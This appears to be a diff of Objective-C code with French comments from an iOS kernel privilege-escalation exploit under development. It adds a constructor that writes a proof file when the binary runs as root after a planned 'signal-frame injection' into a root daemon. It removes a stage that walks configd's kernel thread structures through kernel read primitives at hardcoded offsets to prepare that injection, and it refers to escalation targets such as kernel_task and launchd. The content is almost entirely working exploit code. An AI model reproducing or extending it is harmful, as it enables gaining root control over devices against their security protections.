@@ -20,6 +20,8 @@
 #import <pthread.h>
 #import <sys/ucontext.h>
 #import <dlfcn.h>
+#import <sys/stat.h>
+#import <crt_externs.h>
 
 // v178 : capture des 29 registres du cadre de signal, sans rien restaurer.
 static volatile uint64_t v178Regs[29];
@@ -91,6 +93,57 @@ static void v167NoopSignalHandler(int signo) { (void)signo; }
 // (build v130 en echec), alors que les symboles sont bien dans libSystem.
 extern int proc_listallpids(void *buffer, int buffersize);
 extern int proc_name(int pid, void *buffer, uint32_t buffersize);
+
+// v182 : preuve d'execution en root.  Si le binaire est charge par un daemon
+// root (injection signal-frame), ce constructeur s'execute avant main en uid 0,
+// ecrit la preuve, puis sort.  En lancement normal (uid 501) il ne fait rien.
+static void TerminusWriteRootExecProof(const char *path, const char *arg0)
+{
+    int fd = open(path, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    if (fd < 0) return;
+    char line[512];
+    int length = snprintf(line, sizeof(line),
+        "uid=%u euid=%u getuid=%u geteuid=%u pid=%d argv0=%s\n",
+        (unsigned)getuid(), (unsigned)geteuid(), (unsigned)getuid(),
+        (unsigned)geteuid(), (int)getpid(), arg0 ? arg0 : "?");
+    if (length > 0 && (size_t)length < sizeof(line)) {
+        ssize_t ignored = write(fd, line, (size_t)length);
+        (void)ignored;
+    }
+    fsync(fd);
+    close(fd);
+    chown(path, 0, 0);
+    chmod(path, 0644);
+}
+
+__attribute__((constructor))
+static void TerminusRootExecProofConstructor(void)
+{
+    if (getuid() != 0 || geteuid() != 0) return;
+
+    char **argv = _NSGetArgv();
+    char *arg0 = (argv && argv[0]) ? argv[0] : NULL;
+    if (arg0) {
+        const char *slash = strrchr(arg0, '/');
+        if (slash) {
+            size_t dirLength = (size_t)(slash - arg0);
+            const char *suffixes[] = {"/Documents/r", "/tmp/r"};
+            for (int i = 0; i < 2; i++) {
+                size_t suffixLength = strlen(suffixes[i]);
+                char container[1024];
+                if (dirLength + suffixLength < sizeof(container)) {
+                    memcpy(container, arg0, dirLength);
+                    memcpy(container + dirLength, suffixes[i], suffixLength);
+                    container[dirLength + suffixLength] = '\0';
+                    TerminusWriteRootExecProof(container, arg0);
+                }
+            }
+        }
+    }
+    TerminusWriteRootExecProof("/private/var/tmp/terminus_root_proof", arg0);
+    usleep(200000);
+    _exit(0);
+}
 
 static NSString *SystemValue(const char *name)
 {
@@ -1849,7 +1902,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v181 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v182 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -1925,124 +1978,37 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S19 (v181): les threads de configd =====
+        // ===== S20 (v182): la preuve d'execution en root =====
         //
-        // v180 a identifie configd (pid 48, uid 0) parmi les cibles sures du
-        // fork.  v177 a crashé parce que le thread principal, bloque dans son
-        // run loop, se reveille en permanence : il faut un thread qui RESTE
-        // bloque.  On lit donc l'etat de chaque thread DEUX FOIS, a 200 ms
-        // d'intervalle, et on ne retient que ceux qui restent en TH_WAIT.
-        //
-        // On lit aussi ce dont l'injection aura besoin : le pointeur d'etat
-        // sauvegarde (thread+0x108), le pointeur NEON (thread+0x118), et la
-        // fenetre uthread+0xf0..0xff qui porte uu_siglist (0xf4) et uu_sigmask
-        // (0xfc).
-        //
-        // KRW_TARGET_PID : pid de la cible (defaut 48 = configd).
-        // KRW_THREAD_SKIP : sauter les n premiers threads.
+        // Le constructeur (en haut du fichier) ecrit <conteneur>/Documents/r
+        // quand le binaire tourne en uid 0.  Ici on se contente de la relire :
+        // en lancement normal (uid 501) le fichier est absent, et c'est ce qu'on
+        // veut voir avant l'injection.
         {
-            const char *pidEnv = getenv("KRW_TARGET_PID");
-            int targetPid = pidEnv ? atoi(pidEnv) : 48;
-            const char *skipEnv = getenv("KRW_THREAD_SKIP");
-            int skip = skipEnv ? atoi(skipEnv) : 0;
-
-            uint64_t dc = 0, dt = 0, dp = 0, dthread = 0, dtro = 0, dcred = 0;
-            BOOL ok = [self chainResolveFull:targetPid c:&dc t:&dt p:&dp
-                                      thread:&dthread tro:&dtro
-                                  credential:&dcred];
-            b1bOps += 6;
-            char comm[17] = {0};
-            if (ok && dp && safe(dp) &&
-                krw_kreadbuf(dp + 0x55c, comm, 16) == KRWStatusOK) {
-                b1bOps++;
+            NSString *doc = NSSearchPathForDirectoriesInDomains(
+                NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+            NSString *path = [doc stringByAppendingPathComponent:@"r"];
+            NSString *content = nil;
+            if (path) {
+                content = [NSString stringWithContentsOfFile:path
+                                                   encoding:NSUTF8StringEncoding
+                                                      error:nil];
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S19_TARGET pid=%d ok=%d proc=%#llx nom=%s skip=%d ops=%d",
-                targetPid, ok, dp, comm, skip, b1bOps]];
-
-            if (ok && dp && safe(dp)) {
-                uint64_t headAddr = dp + 0x90;
-                uint64_t rawFirst = 0;
-                if (krw_kreadbuf(headAddr, &rawFirst, sizeof(rawFirst)) ==
-                    KRWStatusOK) {
-                    b1bOps++;
-                    uint64_t cur = dec39(rawFirst);
-                    int walked = 0;
-                    for (int i = 0; i < 8 && b1bOps < B1B_BUDGET - 10; i++) {
-                        if (!safe(cur)) break;
-                        uint64_t pair[2] = {0, 0};
-                        if (krw_kreadbuf(cur + 0x118, pair, sizeof(pair)) !=
-                            KRWStatusOK) {
-                            b1bOps++;
-                            break;
-                        }
-                        b1bOps++;
-                        uint64_t next = dec39(pair[0]);
-                        uint64_t tbase = cur - 0x5d0;
-                        walked++;
-
-                        if (walked > skip) {
-                            uint32_t st1 = 0, st2 = 0;
-                            if (safe(tbase + 0x1f0)) {
-                                krw_kreadbuf(tbase + 0x1f0, &st1, sizeof(st1));
-                                b1bOps++;
-                            }
-                            usleep(200000);
-                            if (safe(tbase + 0x1f0)) {
-                                krw_kreadbuf(tbase + 0x1f0, &st2, sizeof(st2));
-                                b1bOps++;
-                            }
-
-                            uint64_t rawSaved = 0, rawNeon = 0;
-                            uint64_t saved = 0, neon = 0;
-                            if (safe(tbase + 0x108)) {
-                                krw_kreadbuf(tbase + 0x108, &rawSaved,
-                                             sizeof(rawSaved));
-                                krw_kreadbuf(tbase + 0x118, &rawNeon,
-                                             sizeof(rawNeon));
-                                b1bOps += 2;
-                                saved = dec39(rawSaved);
-                                neon = dec39(rawNeon);
-                            }
-
-                            uint64_t sigw[2] = {0, 0};
-                            if (safe(cur + 0xf0) &&
-                                krw_kreadbuf(cur + 0xf0, sigw, sizeof(sigw)) ==
-                                    KRWStatusOK) {
-                                b1bOps++;
-                            }
-                            uint32_t siglist =
-                                (uint32_t)((sigw[0] >> 32) & 0xffffffffULL);
-                            uint32_t sigmask =
-                                (uint32_t)((sigw[1] >> 32) & 0xffffffffULL);
-
-                            [self writeRunLog:[NSString stringWithFormat:
-                                @"S19_THR n=%d uthread=%#llx thread=%#llx "
-                                @"etat=%#x->%#x stable=%d saved=%#llx "
-                                @"neon=%#llx neon_ok=%d siglist=%#x "
-                                @"sigmask=%#x ops=%d",
-                                walked, cur, tbase, st1, st2,
-                                (st1 == st2 && (st1 & 0xff) == 0x1) ? 1 : 0,
-                                saved, neon,
-                                (safe(neon) && ((neon & 0xf) == 0)) ? 1 : 0,
-                                siglist, sigmask, b1bOps]];
-                        }
-                        if (!next) break;
-                        cur = next;
-                    }
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S19_WALK walked=%d ops=%d", walked, b1bOps]];
-                }
-            }
+                @"S20_PROOF chemin=%@ present=%d contenu=%@",
+                path ?: @"(inconnu)", content ? 1 : 0,
+                content ?: @"(absent)"]];
             [self writeRunLog:[NSString stringWithFormat:
-                @"S19_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
+                @"S20_UID uid=%u euid=%u gid=%u ops=%d",
+                (unsigned)getuid(), (unsigned)geteuid(), (unsigned)getgid(),
+                b1bOps]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v181: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v182: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
